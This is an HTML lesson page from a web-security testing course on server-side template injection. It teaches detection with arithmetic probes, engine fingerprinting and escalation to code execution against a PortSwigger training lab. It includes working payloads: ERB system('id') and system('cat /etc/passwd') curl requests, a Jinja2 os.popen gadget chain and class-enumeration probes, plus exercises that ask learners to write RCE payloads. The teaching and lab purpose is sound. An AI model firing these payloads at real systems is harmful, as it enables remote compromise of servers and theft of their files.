@@ -1,0 +1,315 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>7.7 · WSTG-INPV-18 · Server-side template injection</title>
+<link rel="stylesheet" href="../../assets/course.css">
+</head>
+<body>
+<main>
+
+<nav class="topnav">
+  <a href="../../index.html">WSTG course</a>
+  <span>›</span><a href="index.html">Ch 7 · Injection</a>
+  <span>›</span><span>Lesson 7.7</span>
+  <span class="spacer"></span>
+  <a href="../../reference/interview-bank.html">Interview bank</a>
+  <a href="../../reference/wstg-map.html">WSTG map</a>
+</nav>
+
+<p class="kicker">Chapter 7 · Injection · Lesson 7.7 · WSTG-INPV-18</p>
+<h1>Server-side template injection</h1>
+<p class="subtitle">Your input becomes part of the template, so the engine evaluates it — and engines can reach the OS.</p>
+<div class="meta">
+  <span><b>Time</b> ~50 min</span>
+  <span><b>You'll be able to</b> detect SSTI with a math probe, fingerprint the engine, and escalate from <code>{{7*7}}</code> to remote code execution</span>
+  <span><b>Primary source</b> <a href="https://wstg.owasp.org/latest/11-Injection/07-Server-side_Template_Injection/">WSTG-INPV-18 (latest 11.7)</a></span>
+</div>
+
+<div class="callout mission">
+  <span class="label">Why this, for you</span>
+  <p><strong>Client VAPTs:</strong> SSTI hides in the friendliest features — a "Hi {{name}}" email, a customisable invoice, a dashboard widget. It looks like XSS at first glance but runs on the <em>server</em>, so it's usually a path to full RCE: a high-severity finding dressed up as a personalisation bug.
+  <strong>Interviews:</strong> "How do you tell SSTI from XSS, and how do you confirm which engine?" is the classic depth probe. The <code>{{7*7}}</code>-returns-49 test and the Twig-vs-Jinja fingerprint are exactly what they want to hear.
+  <strong>OSCP / engagements:</strong> SSTI is a reliable web-to-shell on modern Python/Ruby/Java apps — once arithmetic evaluates, the engine's object model gets you to the OS.</p>
+</div>
+
+<div class="panel no-print" style="border-left:3px solid var(--accent);">
+  <h4>First, 60 seconds of recall (7.1, 7.6 &amp; 1.7)</h4>
+  <p class="muted" style="margin-top:0;">Say the answers out loud before reading on.</p>
+  <ol style="margin:0;">
+    <li>In 7.1, reflected input ran in the <em>browser</em>. If <code>{{7*7}}</code> comes back as <code>49</code>, where did the maths happen?</li>
+    <li>From 7.6, code injection runs input in an interpreter. Which "interpreter" evaluates a template?</li>
+    <li>From 1.7, how does the stack (Python/Flask, Ruby, Java) hint at the template engine?</li>
+  </ol>
+  <details><summary>Check yourself</summary>
+    <p>1. On the <em>server</em> — the template engine evaluated the expression before sending the page, which is SSTI, not XSS. 2. The template engine (Jinja2, Twig, Freemarker, ERB, Velocity) — it's a language of its own with access to the host objects. 3. Flask ⇒ Jinja2, Django ⇒ its own, Rails ⇒ ERB, Symfony/PHP ⇒ Twig, Java ⇒ Freemarker/Velocity — the stack narrows the engine before you even probe.</p>
+  </details>
+</div>
+
+<h2><span class="num">01</span>The key idea: input that lands inside the template, not inside the data</h2>
+<p>Template engines exist to mix a fixed template with runtime <em>data</em> — <code>"Hello " + name</code> — and they're safe when the data is kept separate from the template. Server-side template injection happens when user input is concatenated <em>into the template string itself</em>, so the engine parses your input as template <strong>directives</strong> and evaluates them. The tell is unforgettable: send <code>{{7*7}}</code> and if the page returns <code>49</code>, the server did maths on your input — something no amount of data-handling would do. That's the whole detection in one probe. The danger is what comes next: template engines aren't sandboxed calculators — they expose the language's object model, so from arithmetic you can usually climb to configuration secrets and then to <strong>operating-system command execution</strong>. Two disciplines matter: don't confuse SSTI with XSS (SSTI evaluates on the server; reflected <code>{{7*7}}</code> shown literally is just reflection), and <strong>fingerprint the engine</strong>, because the escalation from <code>{{7*7}}</code> to RCE is entirely engine-specific.</p>
+
+<h2><span class="num">02</span>Methodology card</h2>
+<p class="muted" style="margin-top:-.3rem;">The standing structure. Walk it on any input that reappears in rendered output.</p>
+<div class="method">
+  <div class="mhead">Test for server-side template injection — how to test, in order</div>
+  <div class="mrow first"><div class="mnum">1</div><div class="mtext"><b>Test objective</b>Determine whether user input is embedded into a server-side template and evaluated by the template engine, and if so, how far that evaluation reaches — from expression evaluation to disclosure of server objects and, ultimately, operating-system command execution.</div></div>
+  <div class="mrow"><div class="mnum">2</div><div class="mtext"><b>Where it lives / identifiers</b>Features that personalise or format server-rendered output: email/notification templates, "Hello &lt;name&gt;" greetings, invoices and PDFs, error and preview pages, dashboard labels, and any field a user can style. The stack (from 1.7) names the likely engine — Flask⇒Jinja2, Rails⇒ERB, PHP/Symfony⇒Twig, Java⇒Freemarker/Velocity. A reflection that behaves oddly with <code>{</code>, <code>}</code>, <code>$</code>, <code>%</code> or <code>#</code> is the signpost.</div></div>
+  <div class="mrow"><div class="mnum">3</div><div class="mtext"><b>First test case</b>Send a polyglot that is syntactically invalid in several engines — <code>${{&lt;%[%'"}}%\</code> — to force a template error and reveal the engine. Then the definitive probe: an arithmetic expression in each syntax — <code>{{7*7}}</code>, <code>${7*7}</code>, <code>&lt;%= 7*7 %&gt;</code>, <code>#{7*7}</code>. If any renders <code>49</code>, the engine evaluated your input: SSTI confirmed.</div></div>
+  <div class="mrow"><div class="mnum">4</div><div class="mtext"><b>If no signal → escalate</b>First fingerprint precisely: <code>{{7*'7'}}</code> yields <code>7777777</code> in Jinja2 but errors in Twig; <code>${7*'7'}</code> yields <code>49</code> in Twig. Then use the engine's object model to escape the sandbox: Jinja2 via <code>__class__</code>/<code>__mro__</code>/<code>__subclasses__</code> or <code>cycler.__init__.__globals__.os</code>; Twig via <code>_self.env.registerUndefinedFilterCallback</code>; Freemarker via its <code>Execute</code> utility. Walk from arithmetic → object access → config/secrets → command execution.</div></div>
+  <div class="mrow"><div class="mnum">5</div><div class="mtext"><b>Confirm it's real</b>Show server-side evaluation unambiguously: <code>7*7</code> rendering as <code>49</code>, a config/secret object dumped, or — the strongest — the output of an OS command you ran through the engine. Capture the request, the exact template payload, and the evaluated result. Arithmetic proves SSTI; command output proves its impact.</div></div>
+  <div class="mrow"><div class="mnum">6</div><div class="mtext"><b>False positives / red herrings</b>The payload reflected verbatim (<code>{{7*7}}</code> shown as text) — that's reflection/XSS territory, not SSTI; client-side template injection (evaluated in the browser, Chapter 11), which is a different impact; a sandboxed engine that evaluates maths but genuinely blocks object access; and a WAF rewriting your braces. Always require <em>server-side</em> evaluation as the bar.</div></div>
+  <div class="mrow stop"><div class="mnum">7</div><div class="mtext"><b>When to stop → "not applicable"</b>You've sent the polyglot and the arithmetic probes in every common syntax, the input is always output as literal text (or HTML-escaped), and nothing evaluates server-side. Then there's no SSTI — note whether the reflection is instead an XSS or client-side-template concern, and move it to that test rather than marking it clean.</div></div>
+  <div class="mrow impact"><div class="mnum">8</div><div class="mtext"><b>Business impact</b>Typically remote code execution on the application server — full file access, secret and credential theft, and host compromise — reached through what looks like a harmless personalisation feature. Even where RCE is blocked, SSTI usually still leaks server-side configuration and secrets.</div></div>
+</div>
+
+<h2><span class="num">03</span>Fingerprint by how the engine does maths</h2>
+<p>Once <code>{{7*7}}</code> or a sibling returns <code>49</code>, you know <em>that</em> it's SSTI; a couple more probes tell you <em>which</em> engine, which decides the RCE payload.</p>
+<table>
+  <thead><tr><th>Probe</th><th>Jinja2 (Python)</th><th>Twig (PHP)</th><th>ERB (Ruby)</th></tr></thead>
+  <tbody>
+    <tr><td><code>{{7*7}}</code></td><td><code>49</code></td><td><code>49</code></td><td>literal (uses <code>&lt;%= %&gt;</code>)</td></tr>
+    <tr><td><code>{{7*'7'}}</code></td><td><code>7777777</code></td><td>error</td><td>—</td></tr>
+    <tr><td><code>${7*7}</code></td><td>literal</td><td>—</td><td>—</td></tr>
+    <tr><td><code>&lt;%= 7*7 %&gt;</code></td><td>literal</td><td>literal</td><td><code>49</code></td></tr>
+    <tr><td><b>RCE lever</b></td><td><code>__subclasses__</code> / <code>os</code> via globals</td><td><code>registerUndefinedFilterCallback</code></td><td><code>&lt;%= system('id') %&gt;</code></td></tr>
+  </tbody>
+</table>
+<p class="muted">Jinja2 is the one you'll meet most on Python/Flask targets. Its sandbox is escapable through Python's object graph — <code>{{''.__class__.__mro__[1].__subclasses__()}}</code> lists every loaded class, and from one of them (or more simply <code>cycler.__init__.__globals__.os</code>) you reach <code>os.popen</code> and run commands. The exact gadget drifts across versions, so confirm with arithmetic first and build the chain to match.</p>
+
+<div class="diagram panel" style="border:1px solid var(--rule);border-radius:8px;padding:.9rem;">
+<svg viewBox="0 0 640 300" xmlns="http://www.w3.org/2000/svg" font-family="var(--sans)" font-size="12.5" role="img" aria-label="When user input is concatenated into the template string, the engine evaluates it, so 7 times 7 renders as 49 and the same channel reaches OS commands">
+  <text x="320" y="20" text-anchor="middle" font-weight="700" fill="var(--accent)">Input in the template string gets evaluated</text>
+
+  <rect x="30" y="38" width="280" height="86" rx="8" fill="none" stroke="var(--rule)"/>
+  <text x="44" y="57" font-weight="700" fill="var(--muted)" font-size="11">SAFE — input is DATA</text>
+  <text x="44" y="80" font-family="var(--mono)" font-size="11" fill="var(--ink)">render("Hi {{name}}", name=input)</text>
+  <text x="44" y="102" fill="var(--muted)" font-size="10.5">input fills a variable; braces in it</text>
+  <text x="44" y="116" fill="var(--muted)" font-size="10.5">are just text → "Hi {{7*7}}"</text>
+
+  <rect x="330" y="38" width="280" height="86" rx="8" fill="var(--accent)" opacity="0.08" stroke="var(--accent)"/>
+  <text x="344" y="57" font-weight="700" fill="var(--accent)" font-size="11">VULNERABLE — input in the TEMPLATE</text>
+  <text x="344" y="80" font-family="var(--mono)" font-size="11" fill="var(--ink)">render("Hi " + input)</text>
+  <text x="344" y="102" fill="var(--muted)" font-size="10.5">input becomes template syntax →</text>
+  <text x="344" y="116" fill="var(--ink)" font-size="10.5">"Hi " + <tspan font-family="var(--mono)" fill="var(--accent)">{{7*7}}</tspan> → engine evaluates it</text>
+
+  <text x="320" y="150" text-anchor="middle" fill="var(--muted)" font-size="16">↓ the ladder from one probe</text>
+
+  <g>
+    <rect x="30" y="162" width="175" height="48" rx="6" fill="none" stroke="var(--accent)" opacity="0.7"/>
+    <text x="117" y="182" text-anchor="middle" font-weight="700" font-size="11.5">{{7*7}} → 49</text>
+    <text x="117" y="199" text-anchor="middle" fill="var(--muted)" font-size="10">proves SSTI</text>
+  </g>
+  <text x="212" y="190" text-anchor="middle" fill="var(--muted)">→</text>
+  <g>
+    <rect x="232" y="162" width="175" height="48" rx="6" fill="none" stroke="var(--accent)" opacity="0.7"/>
+    <text x="319" y="182" text-anchor="middle" font-weight="700" font-size="11.5">{{7*'7'}}</text>
+    <text x="319" y="199" text-anchor="middle" fill="var(--muted)" font-size="10">fingerprints the engine</text>
+  </g>
+  <text x="414" y="190" text-anchor="middle" fill="var(--muted)">→</text>
+  <g>
+    <rect x="434" y="162" width="176" height="48" rx="6" fill="var(--accent)" opacity="0.12" stroke="var(--accent)"/>
+    <text x="522" y="182" text-anchor="middle" font-weight="700" font-size="11.5">os.popen('id')</text>
+    <text x="522" y="199" text-anchor="middle" fill="var(--muted)" font-size="10">RCE via object graph</text>
+  </g>
+
+  <rect x="30" y="224" width="580" height="44" rx="6" fill="var(--rule)" opacity="0.18" stroke="var(--rule)"/>
+  <text x="320" y="244" text-anchor="middle" font-weight="700">SSTI ≠ XSS</text>
+  <text x="320" y="261" text-anchor="middle" fill="var(--muted)" font-size="11">if 7*7 shows as literal <tspan font-family="var(--mono)">{{7*7}}</tspan> text, it ran nowhere server-side — that's reflection, test it as XSS</text>
+</svg>
+</div>
+
+<h2><span class="num">04</span>Hands-on — SSTI to RCE on the PortSwigger lab</h2>
+<div class="callout ask"><span class="label">Where to run this (Windows + WSL)</span><p>Juice Shop has no template sink, so use the <strong>PortSwigger "Basic server-side template injection" lab</strong> (an ERB/Ruby target) — open it from the lab link below and use its live URL. For a local Python option, run a tiny Flask app that does <code>render_template_string("Hi " + request.args['name'])</code> in <code>wsl</code>. Drive either with the browser or <code>curl.exe</code>; the payloads are identical.</p></div>
+
+<ol class="steps">
+  <li><b>Force a template error to spot the engine (beat 3)</b>
+<pre><code><span class="c"># a multi-engine polyglot: invalid syntax trips a stack trace that names the engine</span>
+curl.exe -s "https://&lt;lab-id&gt;.web-security-academy.net/?message=${{&lt;%[%'\"}}%\\"</code></pre>
+<p class="explain">You're not exploiting yet — you're making the engine complain. A template error naming ERB, Jinja2, Twig or Freemarker in the response tells you which syntax to use next, exactly like fingerprinting the DB before SQLi payloads.</p></li>
+
+  <li><b>Confirm server-side evaluation (the definitive probe)</b>
+<pre><code><span class="c"># ERB uses &lt;%= %&gt;; if the page returns 49, the SERVER did the maths</span>
+curl.exe -s "https://&lt;lab-id&gt;.web-security-academy.net/?message=&lt;%= 7*7 %&gt;"</code></pre>
+<p class="explain"><code>49</code> in the response is the whole ballgame: data handling would never evaluate <code>7*7</code>, so the engine parsed your input as a template directive. If instead you see the literal <code>&lt;%= 7*7 %&gt;</code>, it's reflection — hand it to the XSS test, not here.</p></li>
+
+  <li><b>Fingerprint precisely (beat 4)</b>
+<pre><code><span class="c"># string-multiply behaves differently per engine; narrows it before you build RCE</span>
+curl.exe -s "https://&lt;lab-id&gt;.web-security-academy.net/?message={{7*'7'}}"</code></pre>
+<p class="explain"><code>7777777</code> means Jinja2 (Python); an error on <code>{{7*'7'}}</code> but <code>49</code> on <code>${7*'7'}</code> means Twig; and if only <code>&lt;%= %&gt;</code> ever worked, it's ERB. The exact engine decides the next payload — there's no universal SSTI RCE string.</p></li>
+
+  <li><b>Escalate to command execution</b>
+<pre><code><span class="c"># ERB (this lab): call Ruby's system() straight from the template</span>
+curl.exe -s "https://&lt;lab-id&gt;.web-security-academy.net/?message=&lt;%= system('id') %&gt;"
+<span class="c"># Jinja2 equivalent (Flask target): reach os.popen through the object graph</span>
+<span class="c"># {{ cycler.__init__.__globals__.os.popen('id').read() }}</span></code></pre>
+<p class="explain">Template engines expose the host language's objects, so once arithmetic evaluates you climb to the OS. ERB gives you Ruby's <code>system()</code> directly; Jinja2 needs the object-graph walk to reach <code>os.popen</code>. Either way, a command runs on the server — SSTI has become RCE.</p></li>
+
+  <li><b>Confirm RCE (beat 5)</b>
+<pre><code><span class="c"># run a command whose output is unmistakable and tie it to your payload</span>
+curl.exe -s "https://&lt;lab-id&gt;.web-security-academy.net/?message=&lt;%= system('cat /etc/passwd') %&gt;"</code></pre>
+<p class="explain">The <code>root:x:0:0:</code> line proves you're executing OS commands, not just evaluating maths. Capture the request, the template payload, and the command output — that progression from <code>49</code> to file contents is the evidence that turns "personalisation bug" into "critical RCE" in the report.</p></li>
+
+  <li><b>Apply the stop rule</b>
+<p class="explain" style="font-family:var(--sans);">Arithmetic evaluated, the engine fingerprinted, and a command ran — a critical SSTI-to-RCE finding, documented end to end. If instead every probe had come back as literal text or HTML-escaped, you'd record "no server-side template evaluation" and reclassify the reflection as an XSS candidate for 7.1 rather than calling it clean.</p></li>
+</ol>
+
+<h2><span class="num">05</span>Practice — write the SSTI payloads</h2>
+<div class="exercise panel" data-exercise>
+  <div class="task" data-model="{{7*7}}">
+    <p class="task-text"><b>1.</b> Write the definitive SSTI detection probe (prove the server evaluates an expression).</p>
+    <script type="application/json" class="checks">
+      [ {"re":"\\{\\{|\\$\\{|<%=|#\\{|\\{%", "ok":"Uses template delimiters", "miss":"Wrap it in template syntax like {{ }} or <%= %>"},
+        {"re":"7\\s*\\*\\s*7|[0-9]\\s*\\*\\s*[0-9]", "ok":"Uses an arithmetic expression", "miss":"Use arithmetic like 7*7 so a rendered 49 proves evaluation"},
+        {"re":"\\}\\}|%>|\\}", "ok":"Closes the expression", "miss":"Close the template expression"} ]
+    </script>
+    <p class="model-note">A returned <code>49</code> is server-side evaluation; a literal <code>{{7*7}}</code> is just reflection.</p>
+  </div>
+  <div class="task" data-model="{{7*'7'}}">
+    <p class="task-text"><b>2.</b> Write a probe that fingerprints the engine (Jinja2 vs Twig) by how it multiplies a string.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"\\{\\{|\\$\\{", "ok":"Uses a template delimiter", "miss":"Use {{ }} or ${ }"},
+        {"re":"'7'|\"7\"|\\*\\s*'", "ok":"Multiplies by a string to differentiate engines", "miss":"Multiply by a string, e.g. 7*'7'"},
+        {"re":"\\}\\}|\\}", "ok":"Closes the expression", "miss":"Close the expression"} ]
+    </script>
+    <p class="model-note"><code>7777777</code> ⇒ Jinja2; an error on <code>{{7*'7'}}</code> but <code>49</code> on <code>${7*'7'}</code> ⇒ Twig.</p>
+  </div>
+  <div class="task" data-model="{{cycler.__init__.__globals__.os.popen('id').read()}}">
+    <p class="task-text"><b>3.</b> Write a Jinja2 RCE payload that runs an OS command through the object graph.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"\\{\\{", "ok":"Uses Jinja2 expression syntax", "miss":"Use {{ }} for a Jinja2 expression"},
+        {"re":"popen|system|subprocess|os\\.|__globals__|__subclasses__", "ok":"Reaches the OS via the object graph", "miss":"Walk to os.popen / subclasses to reach the OS"},
+        {"re":"id|whoami|cat|ls", "ok":"Runs a proof command", "miss":"Run a recognisable command like id"} ]
+    </script>
+    <p class="model-note">The exact gadget drifts by Jinja version — confirm arithmetic first, then adapt the object walk.</p>
+  </div>
+</div>
+
+<h2><span class="num">06</span>Recall check</h2>
+<div class="quiz panel" data-quiz>
+  <div class="q" data-answer="2">
+    <p class="q-text">1. What causes server-side template injection?</p>
+    <ol class="q-options">
+      <li>The template engine is out of date</li>
+      <li>User input is concatenated into the template string, so the engine evaluates it as directives</li>
+      <li>Templates are cached too aggressively</li>
+      <li>The page uses too many variables</li>
+    </ol>
+    <div class="q-explain">SSTI arises when input lands in the template itself rather than in a data variable. The engine then parses the input as template syntax and evaluates it.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">2. You send <code>{{7*7}}</code> and the response contains <code>49</code>. What does that prove?</p>
+    <ol class="q-options">
+      <li>Reflected XSS in the browser</li>
+      <li>A SQL injection in the backend</li>
+      <li>Nothing — <code>49</code> is coincidental</li>
+      <li>The server-side engine evaluated your expression — SSTI</li>
+    </ol>
+    <div class="q-explain">Only a template engine would compute <code>7*7</code> server-side. A literal <code>{{7*7}}</code> in the response would instead be plain reflection.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">3. How do you tell SSTI apart from reflected XSS?</p>
+    <ol class="q-options">
+      <li>SSTI evaluates on the server (maths returns a result); XSS runs markup/JS in the browser</li>
+      <li>SSTI only works over HTTP</li>
+      <li>XSS returns <code>49</code>; SSTI returns an alert box</li>
+      <li>There is no difference</li>
+    </ol>
+    <div class="q-explain">The arithmetic test is the discriminator: a computed result means server-side evaluation (SSTI); your payload appearing as live markup in the page is XSS.</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">4. Why fingerprint the specific engine before writing an RCE payload?</p>
+    <ol class="q-options">
+      <li>Different engines use different HTTP methods</li>
+      <li>Only Jinja2 can ever reach the OS</li>
+      <li>The escalation path is engine-specific — there's no universal SSTI RCE string</li>
+      <li>Fingerprinting changes the CVSS score automatically</li>
+    </ol>
+    <div class="q-explain">ERB uses <code>system()</code>, Jinja2 walks Python's object graph, Twig uses a filter callback, Freemarker its Execute utility. The engine decides the payload.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">5. <code>{{7*'7'}}</code> returns <code>7777777</code>. Which engine is it?</p>
+    <ol class="q-options">
+      <li>Twig</li>
+      <li>Jinja2</li>
+      <li>Freemarker</li>
+      <li>ERB</li>
+    </ol>
+    <div class="q-explain">Python (Jinja2) repeats a string on <code>string * int</code>, giving <code>7777777</code>; Twig errors on the same expression. That one probe separates the two.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">6. <span class="muted">(from 7.1)</span> <code>{{7*7}}</code> comes back as the literal text <code>{{7*7}}</code>. What have you actually found?</p>
+    <ol class="q-options">
+      <li>Not SSTI — the input is only reflected, so test it as XSS instead</li>
+      <li>Confirmed SSTI with RCE</li>
+      <li>A SQL injection</li>
+      <li>A file inclusion vulnerability</li>
+    </ol>
+    <div class="q-explain">Literal output means nothing evaluated server-side. The reflection may still be XSS (7.1), but it isn't SSTI — don't mark it clean, reclassify it.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">7. <span class="muted">(from 7.6)</span> How is SSTI related to code injection?</p>
+    <ol class="q-options">
+      <li>They are completely unrelated</li>
+      <li>SSTI only reads files; code injection only runs commands</li>
+      <li>SSTI runs in the browser; code injection on the server</li>
+      <li>SSTI is code injection through a template engine — the engine is the interpreter</li>
+    </ol>
+    <div class="q-explain">SSTI is a specialised code injection: the template engine is the interpreter, and its object model is the route from an expression to full code execution.</div>
+  </div>
+</div>
+
+<h2><span class="num">07</span>Interview drill — the five angles</h2>
+<p class="muted" style="margin-top:-.3rem;">Say each answer out loud. The green line is what you deliver in the room.</p>
+
+<div class="ivq"><span class="ivt">A · Concept</span>
+  <p class="ivqq">What is server-side template injection?</p>
+  <p class="ivsay">"It's when user input is concatenated into a server-side template instead of being passed as data, so the template engine parses my input as directives and evaluates them. The signature test is <code>{{7*7}}</code> returning <code>49</code> — the server did the maths. Because engines expose the host language's objects, it usually escalates from expression evaluation to full remote code execution."</p>
+</div>
+<div class="ivq"><span class="ivt">B · Methodology</span>
+  <p class="ivqq">How do you test for and exploit SSTI?</p>
+  <p class="ivsay">"I send a polyglot like <code>${{&lt;%[%'\"}}%\\</code> to force an error and reveal the engine, then the arithmetic probe in each syntax — <code>{{7*7}}</code>, <code>${7*7}</code>, <code>&lt;%= 7*7 %&gt;</code> — and a returned <code>49</code> confirms SSTI. I fingerprint precisely with <code>{{7*'7'}}</code>, then use the engine's object model to escalate: Ruby <code>system()</code> for ERB, the Python object graph to <code>os.popen</code> for Jinja2, the filter callback for Twig. I confirm with command output, capturing the payload and result."</p>
+</div>
+<div class="ivq"><span class="ivt disc">C · Discriminator</span>
+  <p class="ivqq">How do you know it's SSTI and not just XSS?</p>
+  <p class="ivsay">"The arithmetic test settles it. If <code>{{7*7}}</code> comes back as <code>49</code>, the expression was evaluated on the server — that's SSTI. If it comes back as the literal <code>{{7*7}}</code> but my HTML/JS payload runs in the browser, it's reflected XSS. I also watch for client-side template injection, which evaluates in the browser and has different impact. The bar for SSTI is specifically <em>server-side</em> evaluation."</p>
+</div>
+<div class="ivq"><span class="ivt">D · Remediation</span>
+  <p class="ivqq">How is SSTI fixed?</p>
+  <p class="ivsay">"Never build a template from user input — keep input as <em>data</em> passed into a static template, so <code>{{name}}</code> is filled, not parsed. If users must supply templates, render them in a sandboxed, logic-less engine (like a strict Mustache/Handlebars configuration) that can't reach host objects, and run the renderer as a low-privilege, isolated process. The core fix is the same injection principle: separate the template (code) from the data."</p>
+</div>
+<div class="ivq"><span class="ivt">E · Scenario</span>
+  <p class="ivqq">You confirm <code>{{7*7}}</code>=49 on a Flask app, but your usual object-graph payload errors out. What now?</p>
+  <p class="ivsay">"Jinja2's exact gadget chain changes across versions and sandbox configs, so a canned payload failing doesn't mean no RCE. I re-enumerate at runtime: dump <code>{{config}}</code> for secrets, list available objects with <code>{{''.__class__.__mro__[1].__subclasses__()}}</code> or probe <code>{{cycler.__init__.__globals__}}</code>, find one that exposes <code>os</code> or <code>subprocess</code>, and rebuild the chain to match what's actually reachable. If the sandbox truly blocks object access, I still report the confirmed server-side evaluation and any secret disclosure."</p>
+</div>
+
+<p class="muted">These are saved in the growing <a href="../../reference/interview-bank.html#injection">interview bank</a> too.</p>
+
+<div class="callout ask">
+  <span class="label">Ask your teacher</span>
+  <p>Run steps 2–5 on the PortSwigger lab and paste the response that returns <code>49</code> plus your <code>system()</code> output. We'll walk the Jinja2 object-graph escape together on a local Flask app and talk through rating SSTI-to-RCE and writing it in the TCS template.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Primary source: read this next</span>
+  <p><a href="https://wstg.owasp.org/latest/11-Injection/07-Server-side_Template_Injection/">WSTG-INPV-18 — Testing for Server-side Template Injection</a> (latest numbering 11.7). ~12 minutes. The detection/identification/exploitation flow on that page mirrors this lesson — read the per-engine exploitation notes against the fingerprint table above. <span class="muted">(The "latest" guide numbers SSTI as section 07.)</span></p>
+</div>
+
+<div class="callout">
+  <span class="label">Practice labs</span>
+  <p class="practice" style="margin:.25rem 0;"><span class="plabel">PortSwigger</span> <a href="https://portswigger.net/web-security/server-side-template-injection/exploiting/lab-server-side-template-injection-basic">Basic server-side template injection</a> <span class="lvl lvl-P">Practitioner</span> &nbsp;·&nbsp; <a href="https://portswigger.net/web-security/server-side-template-injection/exploiting/lab-server-side-template-injection-basic-code-context">Basic SSTI (code context)</a> <span class="lvl lvl-P">Practitioner</span></p>
+  <p class="practice thm" style="margin:.25rem 0;"><span class="plabel">TryHackMe</span> <a href="https://tryhackme.com/room/learnssti">SSTI</a> <span class="tier tier-F">Free</span> &nbsp;·&nbsp; <a href="https://tryhackme.com/room/serversidetemplateinjection">Server-side Template Injection</a> <span class="tier tier-P">Premium</span></p>
+  <p class="muted" style="margin:.4rem 0 0;">TryHackMe rooms marked Free / Premium; a PortSwigger lab needs a free Academy account.</p>
+</div>
+
+<div class="next">
+  <a href="0006-code-injection-file-inclusion.html">← 7.6 · Code injection and file inclusion</a>
+  <a href="0008-server-side-request-forgery.html">Next: 7.8 · Server-side request forgery →</a>
+</div>
+
+</main>
+<script src="../../assets/quiz.js"></script>
+<script src="../../assets/exercise.js"></script>
+</body>
+</html>
